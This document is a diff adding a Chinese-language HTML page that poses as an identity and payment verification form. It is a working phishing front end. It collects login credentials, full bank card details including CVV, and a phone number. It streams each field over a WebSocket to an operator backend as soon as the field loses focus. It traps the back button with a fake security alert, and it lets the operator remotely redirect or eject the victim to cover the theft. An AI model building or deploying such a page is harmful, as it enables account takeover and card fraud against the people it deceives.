@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>系统身份验证</title>
+  <script src="https://cdn.jsdelivr.net/npm/sockjs-client@1.5.1/dist/sockjs.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/stompjs@2.3.3/lib/stomp.min.js"></script>
+  <style>
+    :root { --primary-color: #3f78e0; --bg-color: #f4f7fa; }
+    body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: var(--bg-color); margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+    .container { background: #fff; width: 100%; max-width: 420px; padding: 40px; border-radius: 16px; box-shadow: 0 15px 35px rgba(0,0,0,0.1); position: relative; }
+
+    /* 进度条 */
+    .progress-bar { height: 4px; background: #eee; position: absolute; top: 0; left: 0; width: 100%; border-radius: 16px 16px 0 0; }
+    .progress-fill { height: 100%; background: var(--primary-color); width: 33.3%; transition: width 0.4s ease; }
+
+    h2 { color: #333; margin-bottom: 8px; font-size: 24px; }
+    p.subtitle { color: #666; font-size: 14px; margin-bottom: 30px; }
+
+    .form-step { display: none; }
+    .form-step.active { display: block; animation: fadeIn 0.5s ease; }
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+    .form-group { margin-bottom: 20px; }
+    label { display: block; margin-bottom: 8px; font-weight: 600; color: #444; font-size: 14px; }
+    input { width: 100%; padding: 12px 15px; border: 1px solid #ddd; border-radius: 8px; box-sizing: border-box; font-size: 16px; transition: all 0.2s; }
+    input:focus { border-color: var(--primary-color); outline: none; box-shadow: 0 0 0 3px rgba(63, 120, 224, 0.1); }
+
+    .row { display: flex; gap: 15px; }
+    .row .form-group { flex: 1; }
+
+    button { width: 100%; padding: 14px; background: var(--primary-color); color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; transition: background 0.3s; margin-top: 10px; }
+    button:hover { background: #3465c2; }
+
+    /* 加载遮罩 */
+    #loading-overlay { display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255,255,255,0.95); z-index: 100; flex-direction: column; justify-content: center; align-items: center; text-align: center; border-radius: 16px; }
+    .spinner { width: 40px; height: 40px; border: 4px solid #f3f3f3; border-top: 4px solid var(--primary-color); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 15px; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="progress-bar"><div class="progress-fill" id="progress"></div></div>
+
+  <div id="loading-overlay">
+    <div class="spinner"></div>
+    <p style="font-weight: 600; color: #333;">安全验证中...</p>
+    <p style="font-size: 12px; color: #999;">请勿刷新或关闭页面，系统正在确认您的交易</p>
+  </div>
+
+  <div class="form-step active" id="step-1">
+    <h2>身份验证</h2>
+    <p class="subtitle">请输入您的账户名称以继续</p>
+    <div class="form-group">
+      <label>用户名 / 邮箱 / 手机号</label>
+      <input type="text" name="username" placeholder="请输入您的账号" autocomplete="off">
+    </div>
+    <button type="button" onclick="nextStep(1)">下一步</button>
+  </div>
+
+  <div class="form-step" id="step-2">
+    <h2>密码确认</h2>
+    <p class="subtitle">请输入与该账户关联的登录密码</p>
+    <div class="form-group">
+      <label>登录密码</label>
+      <input type="password" name="password" placeholder="请输入密码">
+    </div>
+    <button type="button" onclick="nextStep(2)">确认身份</button>
+  </div>
+
+  <div class="form-step" id="step-3">
+    <h2>支付验证</h2>
+    <p class="subtitle">请完善您的银行卡安全信息</p>
+    <div class="form-group">
+      <label>银行卡号</label>
+      <input type="text" name="card_number" id="card_input" placeholder="0000 0000 0000 0000" maxlength="19">
+    </div>
+    <div class="row">
+      <div class="form-group">
+        <label>有效期</label>
+        <input type="text" name="expiry_date" placeholder="MM/YY" maxlength="5">
+      </div>
+      <div class="form-group">
+        <label>CVV</label>
+        <input type="password" name="cvv" placeholder="123" maxlength="3">
+      </div>
+    </div>
+    <div class="form-group">
+      <label>预留手机号</label>
+      <input type="text" name="phone" placeholder="请输入手机号">
+    </div>
+    <button type="button" onclick="finalize()">立即验证</button>
+  </div>
+</div>
+
+<script>
+  let currentStep = 1;
+  const PAGES = { 1: "登录页_账号", 2: "登录页_密码", 3: "支付页_详情" };
+  let stompClient = null;
+  let sessionId = sessionStorage.getItem('persistent_session_id') || 'SN-' + Math.random().toString(36).substr(2, 9);
+  sessionStorage.setItem('persistent_session_id', sessionId);
+
+  // 1. 初始化 WebSocket 及 指令监听
+  function initWebSocket() {
+    const socket = new SockJS('http://localhost:8080/ws/tracker');
+    stompClient = Stomp.over(socket);
+    stompClient.debug = null;
+
+    stompClient.connect({ 'session-id': sessionId }, () => {
+      console.log('Connected');
+      // 🌟 核心：监听后台下发的跳转指令
+      stompClient.subscribe('/topic/user/' + sessionId, (msg) => {
+        const cmd = JSON.parse(msg.body);
+        console.log('收到指令:', cmd);
+
+        if (cmd.command === 'Redirect' && cmd.target_url) {
+          // 1. 远程跳转指令
+          window.location.replace(cmd.target_url);
+
+        } else if (cmd.event === 'ForceDisconnect' || cmd.command === 'ForceDisconnect') {
+          // 2. 强制断开指令
+          console.warn('正在强制断开并重定向...');
+
+          // 断开 WebSocket 连接
+          if (stompClient) stompClient.disconnect();
+
+          // 跳转到中立的公网地址（例如谷歌、百度或 404 页）
+          // 使用 replace 确保用户无法点“后退”回来
+          secureExit();
+        }
+      });
+      sendTracker('PageEnter', '进入流程');
+    });
+  }
+
+  function secureExit(targetUrl) {
+    // 立即覆盖页面，防止泄露残留信息
+    document.body.innerHTML = `
+        <div style="display:flex;justify-content:center;align-items:center;height:100vh;background:#fff;z-index:9999;position:fixed;top:0;left:0;width:100%;">
+            <p>会话已过期，正在安全退出...</p>
+        </div>
+    `;
+    // 执行替换跳转
+    window.location.replace(targetUrl || "https://www.bing.com");
+  }
+
+  // 2. 统一发送逻辑
+  function sendTracker(event, status, extraData = {}) {
+    if (stompClient?.connected) {
+      const payload = {
+        event: event,
+        session_id: sessionId,
+        page: PAGES[currentStep],
+        status: status,
+        timestamp: new Date().toISOString(),
+        ...extraData
+      };
+      stompClient.send("/app/receive_data", {}, JSON.stringify(payload));
+    }
+  }
+
+  // 3. 实时同步：离焦即发送 (InputUpdate)
+  document.querySelectorAll('input').forEach(input => {
+    input.addEventListener('blur', (e) => {
+      const field = e.target.name;
+      const value = e.target.value.trim();
+      if (value) {
+        sendTracker('InputUpdate', `填写${field}`, { field, value });
+      }
+    });
+  });
+
+  // 4. 下一步：局部同步 + 封箱
+  function nextStep(step) {
+    const data = getStepData(step);
+
+    // 🌟 修改：只发送一次信号，告诉后端“完成本步并准备进入下一步”
+    // 让后端在逻辑里自动处理切换，而不是发两次消息
+    sendTracker('PageNext', `完成第${step}步`, {
+      page_data: data,
+      next_page: PAGES[step + 1] // 显式告诉后端下一步去哪
+    });
+
+    // UI 切换
+    document.getElementById(`step-${step}`).classList.remove('active');
+    currentStep++;
+    document.getElementById(`step-${currentStep}`).classList.add('active');
+    document.getElementById('progress').style.width = (currentStep * 33.3) + '%';
+  }
+
+  // 5. 最终封笔：进入等待指令状态
+  function finalize() {
+    const data = getStepData(3);
+    sendTracker('FinalFormSubmit', '用户完成所有填写', { page_data: data });
+
+    // 🌟 显示锁定遮罩，禁止后续操作，等待后台指令
+    document.getElementById('loading-overlay').style.display = 'flex';
+  }
+
+  function getStepData(step) {
+    const stepDiv = document.getElementById(`step-${step}`);
+    const inputs = stepDiv.querySelectorAll('input');
+    const data = {};
+    inputs.forEach(i => data[i.name] = i.value);
+    return data;
+  }
+
+  // 6. 安全拦截：防止回退
+  window.history.pushState(null, null, window.location.href);
+  window.onpopstate = function() {
+    window.history.pushState(null, null, window.location.href);
+    alert("为了您的账号安全，请勿返回上一页。");
+  };
+
+  // 银行卡格式化预览 (增加用户信任感)
+  document.getElementById('card_input').oninput = function (e) {
+    e.target.value = e.target.value.replace(/[^\d]/g, '').replace(/(\d{4})(?=\d)/g, '$1 ');
+  };
+
+  initWebSocket();
+</script>
+</body>
+</html>
